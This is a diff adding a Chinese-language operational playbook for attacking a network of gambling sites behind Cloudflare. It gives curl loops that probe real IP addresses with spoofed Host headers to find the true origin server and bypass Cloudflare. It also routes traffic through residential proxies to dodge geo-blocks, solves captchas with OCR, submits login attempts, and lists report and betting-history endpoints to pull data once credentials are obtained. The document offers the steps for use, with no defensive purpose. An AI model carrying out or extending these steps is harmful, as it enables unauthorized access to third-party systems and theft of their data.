@@ -1,0 +1,44 @@
+# yyl3 线路免 CF 源站定位 + vhost 直连（通用打法）
+
+## 场景
+同族白标博彩站群，业务域名走 Cloudflare（104.18.8/9.118 段），每个「线路」是独立子域 vhost。目标：定位某条线路的真实源站并绕过 CF 直连，为后续无挑战登录/报表接口铺路。
+
+## 前置条件
+- 候选源站 IP 池：已知一台源站（如 216.250.97.6）+ 站群内其余已知源站，逐台试探。
+- 出口：源站可能有 geo 封禁，建议用 TW/邻近地区住宅代理（本例 CliProxy TW 网关），通过代理 CONNECT 到目标 IP:443。
+- 工具：curl（支持 -x CONNECT https）、ddddocr（验证码 OCR）。
+
+## 步骤 1：逐 IP 恰 1 发试探（判据=Host 匹配返回非空 body）
+```bash
+HOST='8936097313-yyl3.mm555.co'   # 换成你的目标线路域
+for IP in 216.250.97.6 43.154.41.169 101.32.58.61 194.29.187.171 \
+          103.73.67.194 34.80.238.21 216.250.97.135 194.29.187.202 \
+          216.250.96.42; do
+  curl -sk -x <proxy> "https://$IP/" -H "Host: $HOST" -o r_$IP.txt -w "$IP => %{http_code} %{size_download}\n"
+done
+```
+**判据**：唯一一台返回 200 且 size>0（本例 216.250.96.42 → 200/7974B，body 含 `<title>用户登录`）；其余 8 台均 200/0B（nginx default_server catch-all，Host 不匹配）。响应头无 cf-ray/cf-mitigated = 已绕过 CF。
+
+## 步骤 2：确权 + 登录链可用性验证
+```bash
+# 登录页（应 200 ~7KB）
+curl -sk -x <proxy> "https://216.250.96.42/Member/Login" -H "Host: $HOST"
+
+# 验证码：GET /Free/VCode → ddddocr 识别
+# 提交登录（若账号走本地 TOTP）
+curl -sk -x <proxy> "https://216.250.96.42/Member/AjaxLogin" \
+  -H "Host: $HOST" -H "Content-Type: application/x-www-form-urlencoded" \
+  -d "account=<user>&password=<pass>&code=<ocr>&mfacode=<totp>"
+```
+判据：返回 JSON `{"State":...,"Msg":...,"Key":...}` —— `Key:"01"` + 「用户名或密码不正确」说明接口链路完整，仅凭据不匹配；State=1/带 Set-Cookie 即登录成功。
+
+## 后续取数
+拿到有效凭据后，经该直连通道：
+- /Mobile/BettingList/TowWeekReport（两周报表）
+- /BettingList/HistoryBetLists（历史投注）
+
+## 失败常见原因
+1. **全部 IP 200/0B**：候选池不含该 vhost 源站，扩池（证书反查/crt.sh/同族 IP 段）。
+2. **TLS 直接断连/403**：源站 geo 封禁，换住宅代理出口地区。
+3. **本机系统代理串台**：curl 必须 -x 显式指定代理（或 --noproxy '*'），否则可能打到错误出口得到假阴性。
+4. **Key:"01" 反复**：账号在该线路登录域不存在（各线路会员库独立），换线路域或找该线路专属账号。
